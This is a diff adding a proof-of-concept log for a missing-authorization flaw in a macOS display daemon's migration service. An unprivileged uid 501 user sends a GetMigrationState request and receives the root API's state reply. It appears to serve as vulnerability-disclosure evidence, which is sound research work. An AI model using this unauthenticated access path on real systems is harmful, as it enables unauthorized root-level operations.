@@ -1,0 +1,14 @@
+# IOMFB_bics_daemon missing-authorization — live PoC output (host 26A5378n, uid=501)
+
+$ id
+uid=501(<user>) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts),79(_appserverusr),80(admin),81(_appserveradm),701(com.apple.sharepoint.group.1),33(_appstore),98(_lpadmin),100(_lpoperator),204(_developer),250(_analyticsusers),395(com.apple.access_ftp),398(com.apple.access_screensharing),399(com.apple.access_ssh),400(com.apple.access_remote_ae)
+
+$ ./bics_probe GetMigrationState
+sending {type=GetMigrationState} to com.apple.iomfb_bics_daemon.migration (uid=501)
+REPLY (uid501 REACHED the root migration API — no auth): <dictionary: 0x105577020> { count = 5, transaction: 0, voucher = 0x0, contents =
+	"grace_period_elapsed_mins" => <uint64: 0x84f577f800319967>: 0
+	"grace_period_expiry_mins" => <uint64: 0x84f577f800319967>: 0
+	"last_executed_stage" => <uint64: 0x84f577f800319967>: 0
+	"panel_state" => <uint64: 0x84f577f800319967>: 0
+	"status" => <uint64: 0x84f577f800319967>: 0
+}
